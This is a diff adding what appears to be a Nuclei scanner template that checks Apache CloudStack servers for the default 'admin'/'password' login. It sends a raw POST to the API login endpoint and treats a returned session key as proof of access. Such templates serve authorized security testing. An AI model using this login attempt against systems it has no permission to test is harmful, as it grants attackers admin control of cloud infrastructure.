@@ -1,0 +1,40 @@
+id: cloudstack-default-login
+name: Apache CloudStack - Default Login
+author: DhiyaneshDK
+severity: high
+description: CloudStack instance discovered using weak default credentials, allows the attacker to gain admin privilege.
+tags:
+- default-login
+- apache
+- cloudstack
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /client/api/ HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: application/json, text/plain, */*
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    command=login&username={{username}}&password={{password}}&domain=%2F&response=json'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - password
+  redirects: true
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, 'application/json')
+    - contains_all(body, 'sessionkey','domainid','userid')
